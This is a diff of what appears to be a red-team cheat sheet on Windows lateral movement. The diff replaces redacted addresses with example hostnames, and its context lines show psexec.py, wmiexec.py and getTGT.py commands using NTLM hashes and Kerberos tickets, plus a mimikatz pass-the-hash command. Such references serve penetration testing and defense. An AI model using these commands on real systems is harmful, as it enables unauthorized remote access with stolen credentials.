@@ -56,7 +56,7 @@ psexec.py -hashes :NTLM_HASH DOMAIN/administrator@TARGET_IP
 
 # With Kerberos ticket
 export KRB5CCNAME=admin.ccache
-psexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
+psexec.py -k -no-pass DOMAIN/administrator@target.domain.com
 ```
 
 ### Impacket smbexec (Stealthier — No Binary Upload)
@@ -92,7 +92,7 @@ wmiexec.py -hashes :NTLM_HASH DOMAIN/administrator@TARGET_IP
 
 # With Kerberos
 export KRB5CCNAME=admin.ccache
-wmiexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
+wmiexec.py -k -no-pass DOMAIN/administrator@target.domain.com
 ```
 
 ```powershell
@@ -219,8 +219,8 @@ export KRB5CCNAME=user.ccache
 getTGT.py DOMAIN/user -aesKey AES256_KEY -dc-ip DC_IP
 
 # Use Kerberos for all subsequent tools
-psexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
-wmiexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
+psexec.py -k -no-pass DOMAIN/user@target.domain.com
+wmiexec.py -k -no-pass DOMAIN/user@target.domain.com
 ```
 
 ```cmd
@@ -238,7 +238,7 @@ sekurlsa::pth /user:user /domain:DOMAIN /ntlm:HASH /run:powershell.exe
 ```bash
 # Use existing .ccache ticket
 export KRB5CCNAME=/path/to/admin.ccache
-psexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
+psexec.py -k -no-pass DOMAIN/admin@target.domain.com
 ```
 
 ```cmd
